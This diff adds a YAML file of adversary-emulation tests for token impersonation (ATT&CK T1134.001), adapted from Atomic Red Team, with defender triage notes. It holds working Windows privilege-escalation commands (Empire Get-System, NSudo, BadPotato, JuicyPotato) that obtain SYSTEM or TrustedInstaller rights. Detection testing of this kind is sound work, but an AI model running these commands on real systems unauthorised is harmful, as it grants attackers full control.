@@ -1,0 +1,276 @@
+attack_technique: T1134.001
+display_name: 'Access Token Manipulation: Token Impersonation/Theft'
+tactics:
+  - privilege-escalation
+  - stealth
+description: |
+  Adversaries with administrator rights, or service accounts holding SeImpersonatePrivilege, take a more powerful token (usually SYSTEM's) and act with it: by impersonating a named pipe client, duplicating a SYSTEM process's token, or abusing services such as the Print Spooler and DCOM (the Potato family).
+defenses:
+  - Removing SeImpersonatePrivilege and SeDebugPrivilege where not needed; disabling the Print Spooler where not
+    needed.
+  - EDR rules for token impersonation and Potato tools.
+tests:
+  - id: 28e675bf-68d4-42aa-b66b-d9143be699cb
+    name: SYSTEM token obtained by named pipe impersonation (Empire Get-System)
+    description: 'Loads Empire''s Get-System and uses its NamedPipe technique: it creates a temporary service (TestSVC)
+      that writes to a named pipe, impersonates the service''s SYSTEM token, then reverts.'
+    source:
+      type: art
+      art_guid: 90db9e27-8e7c-4c04-b602-a45927884966
+      art_name: Named pipe client impersonation
+      changes: Get-System.ps1 comes from the hash-pinned manifest at the commit ART uses and I read it before pinning;
+        the script deletes its service itself, and cleanup checks it is gone; success checks the PowerShell thread
+        ran as SYSTEM (S-1-5-18) before reverting.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: empire-get-system
+      - check: |
+          sc.exe query TestSVC >nul 2>&1 && exit /b 1
+          exit /b 0
+        shell: cmd
+        description: No service named TestSVC exists
+    execute:
+      shell: powershell
+      command: |
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:empire-get-system}")
+        Get-System -Technique NamedPipe -Verbose
+        $who = [System.Security.Principal.WindowsIdentity]::GetCurrent().User.Value
+        Write-Output "Running as $who"
+        Get-System -RevToSelf
+        if ($who -ne "S-1-5-18") { exit 1 }
+        exit 0
+    success_criteria: PowerShell runs as SYSTEM through the impersonated pipe client.
+    cleanup:
+      shell: cmd
+      command: |
+        sc.exe delete TestSVC >nul 2>&1
+        exit /b 0
+      verify: |
+        sc.exe query TestSVC >nul 2>&1 && exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: 'Processes or threads running as SYSTEM or TrustedInstaller that were started from an administrator''s
+        session: named pipe impersonation (a temporary service that writes to a pipe, e.g. Get-System''s TestSVC),
+        SeDebugPrivilege token duplication from winlogon or lsass, NSudo, and Potato exploits (BadPotato through the
+        Print Spooler''s named pipe, JuicyPotato through DCOM). Service TestSVC whose binary path echoes into a named
+        pipe.'
+      false_positives: Rare; legitimate software almost never impersonates SYSTEM from a user session.
+    references:
+      - https://attack.mitre.org/techniques/T1134/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1134.001/T1134.001.yaml
+
+  - id: 509bfe8c-d69c-44d2-8463-1ad68c399810
+    name: SYSTEM token duplicated with SeDebugPrivilege (Empire Get-System)
+    description: 'Loads Empire''s Get-System and uses its Token technique: with SeDebugPrivilege it opens a SYSTEM
+      process, duplicates its token and impersonates it, then reverts.'
+    source:
+      type: art
+      art_guid: 34f0a430-9d04-4d98-bcb5-1989f14719f0
+      art_name: '`SeDebugPrivilege` token duplication'
+      changes: Get-System.ps1 comes from the hash-pinned manifest at the commit ART uses; success checks the PowerShell
+        thread ran as SYSTEM (S-1-5-18) before reverting.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: empire-get-system
+    execute:
+      shell: powershell
+      command: |
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:empire-get-system}")
+        Get-System -Technique Token -Verbose
+        $who = [System.Security.Principal.WindowsIdentity]::GetCurrent().User.Value
+        Write-Output "Running as $who"
+        Get-System -RevToSelf
+        if ($who -ne "S-1-5-18") { exit 1 }
+        exit 0
+    success_criteria: PowerShell runs as SYSTEM through the duplicated token.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'Processes or threads running as SYSTEM or TrustedInstaller that were started from an administrator''s
+        session: named pipe impersonation (a temporary service that writes to a pipe, e.g. Get-System''s TestSVC),
+        SeDebugPrivilege token duplication from winlogon or lsass, NSudo, and Potato exploits (BadPotato through the
+        Print Spooler''s named pipe, JuicyPotato through DCOM).'
+      false_positives: Rare; legitimate software almost never impersonates SYSTEM from a user session.
+    references:
+      - https://attack.mitre.org/techniques/T1134/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1134.001/T1134.001.yaml
+
+  - id: 7c756767-f5db-4809-a5d2-c5bfa283a8b5
+    name: Command run as TrustedInstaller with NSudo
+    description: Runs NSudo to start cmd.exe as TrustedInstaller with every privilege enabled (-U:T -P:E), the account
+      that owns Windows system files.
+    source:
+      type: art
+      art_guid: 7be1bc0f-d8e5-4345-9333-f5f67d742cb9
+      art_name: Launch NSudo Executable
+      changes: NSudo comes from the hash-pinned manifest (release 8.2, as in ART); the command writes whoami /groups
+        to a file instead of opening an interactive cmd, and NSudo waits for it; ART then stops every cmd.exe on the
+        machine, which this test does not; success checks the command ran with the TrustedInstaller SID; cleanup removes
+        the file and is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: nsudo
+    execute:
+      shell: powershell
+      command: |
+        & "#{tool:nsudo}" -U:T -P:E -ShowWindowMode:Hide -Wait "cmd.exe /c whoami /groups > C:\Windows\Temp\simtest-T1134.001-nsudo.txt"
+        Start-Sleep -Seconds 2
+        if (-not (Select-String -Path "C:\Windows\Temp\simtest-T1134.001-nsudo.txt" -SimpleMatch "S-1-5-80-956008885-3418522649-1831038044-1853292631-2271478464" -Quiet -ErrorAction SilentlyContinue)) { exit 1 }
+        exit 0
+    success_criteria: The command runs as TrustedInstaller.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "C:\Windows\Temp\simtest-T1134.001-nsudo.txt" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "C:\Windows\Temp\simtest-T1134.001-nsudo.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'Processes or threads running as SYSTEM or TrustedInstaller that were started from an administrator''s
+        session: named pipe impersonation (a temporary service that writes to a pipe, e.g. Get-System''s TestSVC),
+        SeDebugPrivilege token duplication from winlogon or lsass, NSudo, and Potato exploits (BadPotato through the
+        Print Spooler''s named pipe, JuicyPotato through DCOM). NSudoLG.exe in process telemetry; processes with the
+        TrustedInstaller SID not started by the TrustedInstaller service.'
+      false_positives: Rare; legitimate software almost never impersonates SYSTEM from a user session.
+    references:
+      - https://attack.mitre.org/techniques/T1134/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1134.001/T1134.001.yaml
+
+  - id: b75bd6d1-d065-477c-af1a-fcd08f69070f
+    name: Command run as SYSTEM with BadPotato (Print Spooler pipe impersonation)
+    description: Runs ART's BadPotato, which coerces the Print Spooler into connecting to its named pipe, impersonates
+      SYSTEM and starts a command.
+    source:
+      type: art
+      art_guid: 9c6d799b-c111-4749-a42f-ec2f8cb51448
+      art_name: Bad Potato
+      changes: BadPotato comes from the hash-pinned manifest; the command writes whoami /user to a file instead of
+        starting Notepad, so success can check it ran as SYSTEM (S-1-5-18); the Print Spooler must be running; ART
+        stops every Notepad and BadPotato on the machine, while this test stops only the BadPotato it started; cleanup
+        removes the file and is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-badpotato
+      - check: if ((Get-Service Spooler -ErrorAction SilentlyContinue).Status -eq "Running") { exit 0 } else { exit
+          1 }
+        shell: powershell
+        description: The Print Spooler is running
+    execute:
+      shell: powershell
+      command: |
+        $p = Start-Process -FilePath "#{tool:art-badpotato}" -ArgumentList "cmd.exe /c whoami /user > C:\Windows\Temp\simtest-T1134.001-badpotato.txt" -PassThru -WindowStyle Hidden
+        for ($i = 0; $i -lt 20 -and -not (Test-Path "C:\Windows\Temp\simtest-T1134.001-badpotato.txt"); $i++) { Start-Sleep -Seconds 1 }
+        Start-Sleep -Seconds 1
+        Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue
+        if (-not (Select-String -Path "C:\Windows\Temp\simtest-T1134.001-badpotato.txt" -SimpleMatch "S-1-5-18" -Quiet -ErrorAction SilentlyContinue)) { exit 1 }
+        exit 0
+    success_criteria: The command runs as SYSTEM.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "C:\Windows\Temp\simtest-T1134.001-badpotato.txt" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "C:\Windows\Temp\simtest-T1134.001-badpotato.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'Processes or threads running as SYSTEM or TrustedInstaller that were started from an administrator''s
+        session: named pipe impersonation (a temporary service that writes to a pipe, e.g. Get-System''s TestSVC),
+        SeDebugPrivilege token duplication from winlogon or lsass, NSudo, and Potato exploits (BadPotato through the
+        Print Spooler''s named pipe, JuicyPotato through DCOM). spoolsv.exe connecting to a pipe of an unusual process;
+        children running as SYSTEM.'
+      false_positives: Rare; legitimate software almost never impersonates SYSTEM from a user session.
+    references:
+      - https://attack.mitre.org/techniques/T1134/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1134.001/T1134.001.yaml
+
+  - id: fce1e581-cad8-4e88-8bb4-921b09ed9778
+    name: Command run as SYSTEM with JuicyPotato (DCOM)
+    description: Runs JuicyPotato, which tricks a DCOM server running as SYSTEM into authenticating to a local listener
+      and uses that token to start a command.
+    source:
+      type: art
+      art_guid: f095e373-b936-4eb4-8d22-f47ccbfbe64a
+      art_name: Juicy Potato
+      changes: JuicyPotato comes from the hash-pinned manifest (release v0.1, as in ART); it works only up to Windows
+        10 1803 and Server 2016, so the test is skipped on later builds; the command writes whoami /user to a file
+        instead of starting Notepad, so success can check it ran as SYSTEM (S-1-5-18); cleanup removes the file and
+        is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      listening_port:
+        description: Local COM server port.
+        type: string
+        default: '7777'
+      target_CLSID:
+        description: CLSID of a DCOM server running as SYSTEM.
+        type: string
+        default: '{F7FD3FD6-9994-452D-8DA7-9A8FD87AEEF4}'
+    dependencies:
+      - tool: juicypotato
+      - check: if ([Environment]::OSVersion.Version.Build -le 17134) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Windows 10 1803 / Server 2016 or older (JuicyPotato was fixed after that)
+    execute:
+      shell: powershell
+      command: |
+        & "#{tool:juicypotato}" -l #{listening_port} -t * -p "$env:windir\System32\cmd.exe" -a "/c whoami /user > C:\Windows\Temp\simtest-T1134.001-juicy.txt" -c "#{target_CLSID}"
+        Start-Sleep -Seconds 2
+        if (-not (Select-String -Path "C:\Windows\Temp\simtest-T1134.001-juicy.txt" -SimpleMatch "S-1-5-18" -Quiet -ErrorAction SilentlyContinue)) { exit 1 }
+        exit 0
+    success_criteria: The command runs as SYSTEM.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "C:\Windows\Temp\simtest-T1134.001-juicy.txt" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "C:\Windows\Temp\simtest-T1134.001-juicy.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'Processes or threads running as SYSTEM or TrustedInstaller that were started from an administrator''s
+        session: named pipe impersonation (a temporary service that writes to a pipe, e.g. Get-System''s TestSVC),
+        SeDebugPrivilege token duplication from winlogon or lsass, NSudo, and Potato exploits (BadPotato through the
+        Print Spooler''s named pipe, JuicyPotato through DCOM).'
+      false_positives: Rare; legitimate software almost never impersonates SYSTEM from a user session.
+    references:
+      - https://attack.mitre.org/techniques/T1134/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1134.001/T1134.001.yaml
